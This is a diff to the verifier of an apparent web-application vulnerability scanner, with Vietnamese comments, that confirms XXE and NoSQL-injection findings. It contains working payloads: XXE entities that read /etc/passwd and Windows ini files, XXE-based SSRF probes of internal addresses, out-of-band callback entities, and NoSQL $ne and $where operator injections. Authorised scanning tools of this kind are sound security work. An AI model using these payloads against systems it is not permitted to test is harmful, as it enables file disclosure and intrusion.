@@ -23,8 +23,8 @@ import httpx
 from webproof.evidence_capture import capture as _capture
 from webproof.http_client import ScopeGuard
 from webproof.models import Finding, InjectionPoint, Session
-from webproof.scan_helpers import (body as _body, marker_beyond_echo,
-                                   request_kwargs as _request_kwargs)
+from webproof.scan_helpers import (body as _body, json_operator_body, marker_beyond_echo,
+                                   request_kwargs as _request_kwargs, xxe_body_payload)
 from webproof.text_compare import similarity
 
 logger = logging.getLogger("webproof.verifier")
@@ -36,6 +36,20 @@ def _now() -> str:
 
 def _similarity(left: str, right: str) -> float:
     return similarity(left, right)
+
+
+_SQL_ENGINE_RE = re.compile(r'mysql|mariadb|postgre|sqlite|mssql|sql syntax|sqlstate', re.I)
+
+
+def _content_after_nonce(text: str, nonce: str) -> str:
+    """Nội dung mà entity XXE bung ra, ngay sau nonce trong phản hồi.
+
+    Không gắn với thẻ đóng nào: khuôn thật là <login>…</login>, không phải <foo>.
+    Lấy đoạn từ sau nonce tới thẻ kế tiếp, bỏ `&xxe;` chưa bung → còn lại là nội
+    dung file/resource thật thì mới coi là bằng chứng; rỗng tức entity không bung."""
+    after = text[text.index(nonce) + len(nonce):]
+    segment = after.split("<", 1)[0]          # tới thẻ đóng kế tiếp (bất kỳ tên gì)
+    return segment.replace("&xxe;", "").strip()
 
 
 def _browser_url(ip: InjectionPoint, value: str) -> str:
@@ -124,7 +138,8 @@ class Verifier:
             if self.session.cookies:
                 kwargs["cookies"] = self.session.cookies
             if self.session.headers:
-                kwargs["headers"] = self.session.headers
+                # Gộp, KHÔNG ghi đè: điểm chèn thân đã đặt Content-Type, phải giữ.
+                kwargs["headers"] = {**self.session.headers, **kwargs.get("headers", {})}
         response = self.guard.request(ip.method, ip.url, **kwargs)
         self._tls.last_response = response
         return response
@@ -268,28 +283,39 @@ class Verifier:
         return "unconfirmed"
 
     def _verify_xxe(self, finding: Finding, ip: InjectionPoint) -> str:
-        if ip.method.upper() != "POST":
+        if ip.method.upper() not in ("POST", "PUT"):
             finding.verification = {"method": "entity-expansion", "oracle": "unsupported-method"}
             return "unconfirmed"
 
-        headers = {"Content-Type": "application/xml"}
+        if ip.is_body_point:
+            headers = {"Content-Type": ip.content_type or "application/xml"}
+        else:
+            headers = {"Content-Type": "application/xml"}
         if self.session and self.session.headers:
             headers.update(self.session.headers)
         cookies = self.session.cookies if self.session else None
 
         # --- Stage 1: Classic entity expansion (file read) ---
         nonce = f"WPXXE_{secrets.token_hex(8)}"
+
+        def _xxe(system_uri: str, *, with_nonce: bool = True) -> bytes:
+            """Payload XXE: chèn vào KHUÔN thật nếu là điểm chèn thân, nếu không
+            dùng <foo> chung. with_nonce=False cho OOB (không cần phản chiếu)."""
+            prefix = nonce if with_nonce else ""
+            if ip.is_body_point:
+                return xxe_body_payload(ip.body, system_uri, entity="xxe", prefix=prefix).encode()
+            ref = f"{prefix}&xxe;"
+            return (f'<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "{system_uri}">]>'
+                    f"<foo>{ref}</foo>").encode()
+
         baseline = _body(self._request(ip, ip.params.get(ip.param, "")))
         for target_file in ("/etc/hostname", "/etc/passwd", "C:/Windows/win.ini", "C:/Windows/system.ini"):
-            payload = (f'<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file://{target_file}">]>'
-                       f"<foo>{nonce}&xxe;</foo>")
-            response = self.guard.request("POST", ip.url, content=payload.encode(),
+            payload = _xxe(f"file://{target_file}")
+            response = self.guard.request(ip.method, ip.url, content=payload,
                                           headers=headers, cookies=cookies)
             text = _body(response)
             if nonce in text and text != baseline:
-                after_nonce = text[text.index(nonce) + len(nonce):]
-                stripped = after_nonce.replace("&xxe;", "").replace("</foo>", "").strip()
-                if stripped:
+                if _content_after_nonce(text, nonce):
                     finding.verification = {"method": "entity-expansion", "oracle": "xxe-file-content-after-marker",
                                             "nonce": nonce, "target_file": target_file}
                     finding.evidence = f"XXE: entity expansion đọc được nội dung {target_file}"
@@ -302,15 +328,11 @@ class Verifier:
             "http://[::1]:80/",
         ]
         for ssrf_url in ssrf_targets:
-            ssrf_payload = (f'<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "{ssrf_url}">]>'
-                            f"<foo>{nonce}&xxe;</foo>")
-            response = self.guard.request("POST", ip.url, content=ssrf_payload.encode(),
+            response = self.guard.request(ip.method, ip.url, content=_xxe(ssrf_url),
                                           headers=headers, cookies=cookies)
             text = _body(response)
             if nonce in text and text != baseline:
-                after_nonce = text[text.index(nonce) + len(nonce):]
-                content = after_nonce.replace("&xxe;", "").replace("</foo>", "").strip()
-                if content:
+                if _content_after_nonce(text, nonce):
                     finding.verification = {"method": "xxe-ssrf", "oracle": "internal-resource-content",
                                             "nonce": nonce, "ssrf_target": ssrf_url}
                     finding.evidence = f"XXE-SSRF: entity expansion truy cập được internal resource {ssrf_url}"
@@ -320,10 +342,7 @@ class Verifier:
         if self.oob_listener:
             token = f"WPOOB_{secrets.token_hex(8)}"
             callback_url = self.oob_listener.generate_callback_url(token)
-            oob_payload = (f'<?xml version="1.0"?><!DOCTYPE foo '
-                           f'[<!ENTITY xxe SYSTEM "{callback_url}">]>'
-                           f"<foo>&xxe;</foo>")
-            self.guard.request("POST", ip.url, content=oob_payload.encode(),
+            self.guard.request(ip.method, ip.url, content=_xxe(callback_url, with_nonce=False),
                                headers=headers, cookies=cookies)
             time.sleep(3)
             if self.oob_listener.has_token(token):
@@ -339,7 +358,7 @@ class Verifier:
                 f'<!ENTITY % xxe SYSTEM "{callback_url2}">'
                 f'%xxe;]><foo>test</foo>'
             )
-            self.guard.request("POST", ip.url, content=param_entity_payload.encode(),
+            self.guard.request(ip.method, ip.url, content=param_entity_payload.encode(),
                                headers=headers, cookies=cookies)
             time.sleep(3)
             if self.oob_listener.has_token(token2):
@@ -458,6 +477,37 @@ class Verifier:
         return "unconfirmed"
 
     def _verify_nosqli(self, finding: Finding, ip: InjectionPoint) -> str:
+        # Bề mặt THÂN JSON: cặp true/false là object toán tử hợp lệ (không phải
+        # [$ne]= theo-param, cái đó làm thân JSON vỡ). So độ dài để tìm boolean-
+        # differential — field-level $ne/$eq, rồi whole-body $where return true/false.
+        if ip.is_body_point:
+            nonce = f"wp-{secrets.token_hex(6)}"
+            cookies = self.session.cookies if self.session else None
+            headers = {"Content-Type": ip.content_type or "application/json"}
+            if self.session and self.session.headers:
+                headers.update(self.session.headers)
+
+            def _send(body_str: str):
+                return self.guard.request(ip.method, ip.url, content=body_str.encode("utf-8"),
+                                          headers=headers, cookies=cookies)
+
+            pairs = [
+                ("field-ne-eq",
+                 json_operator_body(ip.body, f'{{"$ne":"{nonce}"}}'),     # khớp gần hết
+                 json_operator_body(ip.body, f'{{"$eq":"{nonce}"}}')),    # khớp 0
+                ("where-true-false",
+                 '{"$where":"return true"}', '{"$where":"return false"}'),
+            ]
+            for oracle, true_body, false_body in pairs:
+                t, f = _send(true_body), _send(false_body)
+                if (t.status_code < 400
+                        and not _SQL_ENGINE_RE.search(_body(t))
+                        and len(_body(t)) > len(_body(f)) + 50):
+                    finding.verification = {"oracle": f"boolean-differential:{oracle}"}
+                    finding.evidence = "NoSQL: toán tử true/false tạo khác biệt ổn định trong phản hồi"
+                    return "verified"
+            return "unconfirmed"
+
         true_response = self._request(ip, "[$ne]=")
         false_response = self._request(ip, "[$eq]=webproof-nonexistent")
         if true_response.status_code < 400 and len(_body(true_response)) > len(_body(false_response)) + 50:
